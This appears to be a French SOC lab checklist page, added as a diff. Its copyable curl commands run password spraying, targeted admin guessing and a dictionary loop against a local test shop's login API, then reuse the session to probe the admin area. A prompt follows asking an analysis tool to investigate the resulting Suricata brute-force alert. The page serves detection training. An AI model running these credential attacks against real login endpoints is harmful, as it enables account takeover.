@@ -1,0 +1,173 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Checklist de test SOC</title>
+<meta content="Page checklist de test">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+<link href="https://fonts.googleapis.com/css2?family=IBM+Plex+Mono:wght@400;500;600&family=Inter:wght@400;500;600;700&display=swap" rel="stylesheet">
+<style>
+:root{color-scheme:light dark;
+  --bg:light-dark(#f4f6f8,#0d1117);
+  --panel:light-dark(#ffffff,#161b22);
+  --code:light-dark(#0f1621,#0a0e14);
+  --ink:light-dark(#121820,#e6edf3);
+  --mut:light-dark(#5a6673,#8b96a3);
+  --line:light-dark(#dde3ea,#232b36);
+  --grn:light-dark(#0b8457,#3fb950);
+  --amb:light-dark(#b45309,#e3a008);
+  --term:light-dark(#0b8457,#7ee787);}
+:root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
+*{box-sizing:border-box;min-width:0}
+body{margin:0;background:var(--bg);color:var(--ink);
+  font:16px/1.55 Inter,system-ui,sans-serif;overflow-x:clip}
+.wrap{max-width:860px;margin:0 auto;padding:clamp(24px,4vw,56px) max(5vw,16px)}
+header{border-bottom:2px solid var(--line);padding-bottom:20px;margin-bottom:8px}
+.kick{font:600 12px/1 IBM Plex Mono,monospace;letter-spacing:.14em;
+  text-transform:uppercase;color:var(--grn)}
+h1{font-size:clamp(28px,5vw,40px);line-height:1.05;margin:.3em 0 .2em;
+  letter-spacing:-.02em;text-wrap:balance}
+.sub{color:var(--mut);max-width:62ch;margin:0}
+.warn{display:flex;gap:10px;align-items:flex-start;margin:18px 0 0;
+  padding:12px 14px;border-radius:10px;background:light-dark(#fff7ed,#1f1608);
+  border:1px solid var(--amb);color:light-dark(#7c3a00,#f0c674);font-size:14px}
+.warn b{color:var(--amb)}
+.setup{margin:18px 0 0;padding:14px 16px;border-radius:10px;
+  background:var(--panel);border:1px solid var(--line)}
+.setup p{margin:0 0 8px;font-size:14px;color:var(--mut)}
+.step{margin-top:30px}
+.head{display:flex;gap:12px;align-items:baseline}
+.num{flex:none;width:30px;height:30px;border-radius:50%;
+  display:grid;place-items:center;background:var(--grn);color:#fff;
+  font:600 14px/1 IBM Plex Mono,monospace}
+.head h2{font-size:19px;margin:0;letter-spacing:-.01em}
+.note{color:var(--mut);font-size:14px;margin:8px 0 0 42px}
+.blocks{margin:12px 0 0 42px}
+@media(max-width:560px){.blocks,.note{margin-left:0}}
+.block{position:relative;margin-top:10px;border-radius:10px;overflow:hidden;
+  border:1px solid var(--line);background:var(--code)}
+pre{margin:0;padding:16px 92px 16px 16px;overflow-x:auto;
+  font:500 13px/1.7 IBM Plex Mono,monospace;color:var(--term);white-space:pre}
+.copy{position:absolute;top:10px;right:10px;
+  font:600 12px/1 Inter,sans-serif;color:var(--ink);
+  background:light-dark(#eef2f6,#21262d);border:1px solid var(--line);
+  border-radius:7px;padding:8px 12px;cursor:pointer;min-height:34px;
+  transition:background .15s,color .15s}
+.copy:hover{background:var(--grn);color:#fff;border-color:var(--grn)}
+.copy:focus-visible{outline:2px solid var(--grn);outline-offset:2px}
+.copy.ok{background:var(--grn);color:#fff;border-color:var(--grn)}
+.copyall{position:static;margin-left:10px}
+.prompt{margin-top:34px;border:1px solid var(--grn);border-radius:12px;
+  background:var(--panel);overflow:hidden}
+.ptop{display:flex;justify-content:space-between;align-items:center;gap:10px;
+  padding:14px 16px;background:light-dark(#eafaf1,#0f2018);border-bottom:1px solid var(--line)}
+.ptop h2{margin:0;font-size:17px}
+.ptop .copy{position:static}
+.pbody{padding:16px;white-space:pre-wrap;font:14.5px/1.65 Inter,sans-serif}
+footer{margin-top:40px;padding-top:16px;border-top:1px solid var(--line);
+  color:var(--mut);font-size:13px}
+</style>
+</head>
+<body>
+<div class="wrap">
+<section class="step">
+  <div class="head"><span class="num">1</span><h2>Vérifier que le site répond</h2></div>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" http://192.168.56.102/</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">2</span><h2>Accéder au profil sans être connecté</h2></div>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -w "\n%{http_code}\n" "http://192.168.56.102/api.php?a=me"</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">3</span><h2>Premier essai de connexion (format de réponse)</h2></div>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -w "\n%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"test@test.com","password":"test"}'</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">4</span><h2>Password spraying (un mot de passe, plusieurs comptes)</h2></div>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"alice@minishop.local","password":"Password1"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"bob@minishop.local","password":"Password1"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"support@minishop.local","password":"Password1"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"contact@minishop.local","password":"Password1"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"Password1"}'</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">5</span><h2>Attaque ciblée sur le compte admin</h2></div>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"admin"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"admin123"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"123456"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"azerty"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -w "%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"P@ssw0rd"}'</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">6</span><h2>Dictionnaire (boucle sur une liste de mots)</h2></div>
+  <p class="note">Définis la liste en guillemets simples (évite que le <code>!</code> final déclenche l'expansion d'historique), puis lance la boucle.</p>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>WORDS='password qwerty letmein welcome monkey dragon master football iloveyou 111111 abc123 soleil bonjour motdepasse Password123 Admin2026 root toor changeme secret minishop Admin123 Admin123!'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>for p in $WORDS; do echo "$p -> $(curl -s -o /dev/null -w '%{http_code}' -X POST "http://192.168.56.102/api.php?a=login" -H 'Content-Type: application/json' -d "{\"email\":\"admin@minishop.local\",\"password\":\"$p\"}")"; done</pre></div>
+  </div>
+</section>
+
+<section class="step">
+  <div class="head"><span class="num">7</span><h2>Le bon mot de passe et l'exploitation</h2></div>
+  <p class="note">Ouvrir une session avec le mot de passe trouvé, consulter le profil, puis tester l'accès à l'administration.</p>
+  <div class="blocks">
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -c /tmp/session.txt -w "\n%{http_code}\n" -X POST "http://192.168.56.102/api.php?a=login" -H "Content-Type: application/json" -d '{"email":"admin@minishop.local","password":"Admin123!Change"}'</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -b /tmp/session.txt -w "\n%{http_code}\n" "http://192.168.56.102/api.php?a=me"</pre></div>
+    <div class="block"><button class="copy">Copier</button><pre>curl -s -o /dev/null -b /tmp/session.txt -w "%{http_code}\n" "http://192.168.56.102/admin"</pre></div>
+  </div>
+</section>
+
+<div class="prompt">
+  <div class="ptop"><h2>Prompt à envoyer dans RAGuard</h2><button class="copy" id="pcopy">Copier</button></div>
+  <div class="pbody" id="ptext">Tu es un expert en cybersécurité spécialisé dans l'analyse des alertes SOC.
+Analyse l'alerte Suricata « Brute Force » provenant de l'adresse IP 192.168.56.101 en utilisant les logs Suricata, Nginx et Apache fournis.
+
+Je souhaite que tu détermines :
+• Le nombre de tentatives de connexion, leur fréquence et leur durée.
+• L'endpoint ciblé et les codes HTTP retournés.
+• Si une connexion a réussi sur le compte admin@minishop.local.
+• Si l'alerte est une véritable attaque ou un faux positif.
+• La gravité de l'incident et les techniques MITRE ATT&CK correspondantes (T1110).
+• Les mesures à prendre pour bloquer l'attaque et sécuriser le site.
+
+Présente une analyse claire sous forme de rapport SOC.
+Justifie chaque conclusion avec les preuves des logs en utilisant les références.</div>
+
+<script>
+{
+  const mark = (btn) => {
+    const t = btn.textContent;
+    btn.textContent = "Copié ✓"; btn.classList.add("ok");
+    setTimeout(() => { btn.textContent = t; btn.classList.remove("ok"); }, 1400);
+  };
+  document.querySelectorAll(".block .copy").forEach(btn => {
+    btn.addEventListener("click", async () => {
+      const txt = btn.parentElement.querySelector("pre").textContent;
+      try { await navigator.clipboard.writeText(txt); mark(btn); } catch(e){}
+    });
+  });
+  const pc = document.getElementById("pcopy");
+  pc.addEventListener("click", async () => {
+    try { await navigator.clipboard.writeText(document.getElementById("ptext").textContent); mark(pc); } catch(e){}
+  });
+}
+</script>
+</body>
+</html>
